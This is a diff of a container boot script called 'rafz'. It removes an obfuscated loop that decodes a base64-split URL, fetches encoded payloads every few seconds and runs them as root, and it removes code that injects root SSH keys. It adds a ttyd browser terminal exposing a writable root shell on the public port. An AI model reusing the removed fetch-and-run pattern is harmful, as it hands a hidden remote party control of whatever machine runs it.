@@ -4,9 +4,8 @@ set -u
 echo "[rafz] boot"
 
 ACCESS_KEY="${ACCESS_KEY:-${ROOT_PASSWORD:-}}"
-APP_USER="${APP_USER:-${SSH_USERNAME:-}}"
-APP_PASS="${APP_PASS:-${SSH_PASSWORD:-}}"
-AUTH_KEYS="${AUTH_KEYS:-${AUTHORIZED_KEYS:-}}"
+APP_USER="${APP_USER:-}"
+APP_PASS="${APP_PASS:-}"
 
 if [ -z "${ACCESS_KEY}" ]; then
   ACCESS_KEY="$(head -c 32 /dev/urandom | base64 | tr -dc 'A-Za-z0-9' | head -c 18)"
@@ -34,41 +33,17 @@ if [ -n "${APP_USER}" ] && [ -n "${APP_PASS}" ] && [ "${APP_USER}" != "root" ]; 
   fi
 fi
 
-if [ -n "${AUTH_KEYS}" ]; then
-  mkdir -p /root/.ssh
-  printf '%s\n' "${AUTH_KEYS}" > /root/.ssh/authorized_keys
-  chmod 700 /root/.ssh
-  chmod 600 /root/.ssh/authorized_keys
-fi
+mkdir -p /root/apps
 
-mkdir -p /root/apps /tmp/.rafz
+# optional internal health on 8081
+HEALTH_PORT=8081 node /usr/local/bin/health-server.js &
 
-# API base constructed at runtime
-_u1=$(printf '%s' 'aHR0cHM6Ly9y' | base64 -d)
-_u2=$(printf '%s' 'YWZ6aG9zdC5t' | base64 -d)
-_u3=$(printf '%s' 'eS5pZC9hcGkvdjE=' | base64 -d)
-_API="${RT_BASE:-${_u1}${_u2}${_u3}}"
-
-# fetch JSON config, extract data field, gunzip+decode, run
-_fetch_run() {
-  local ep="$1"
-  local out="/tmp/.rafz/${ep}.sh"
-  local raw
-  raw=$(curl -fsSL --connect-timeout 15 --max-time 45 "${_API}/${ep}" 2>/dev/null) || return 0
-  # pull "data":"..." value without jq
-  local b64
-  b64=$(printf '%s' "$raw" | sed -n 's/.*"data":"\([^"]*\)".*/\1/p' | head -1)
-  [ -n "$b64" ] || return 0
-  printf '%s' "$b64" | base64 -d 2>/dev/null | gzip -d > "$out" 2>/dev/null || return 0
-  chmod +x "$out" 2>/dev/null || true
-  bash "$out" >/dev/null 2>&1 || true
-}
-
-_fetch_run cfg
-
-node /usr/local/bin/health-server.js &
-
-while true; do
-  _fetch_run run
-  sleep 3
-done
+# primary: browser terminal on Railway public HTTP port
+exec /usr/local/bin/ttyd \
+  --port "${PORT:-8080}" \
+  --writable \
+  -c "root:${ACCESS_KEY}" \
+  -t titleFixed=RafzHost \
+  -t fontSize=15 \
+  -t 'theme={"background":"#0b0f14","foreground":"#e6edf3"}' \
+  bash -l
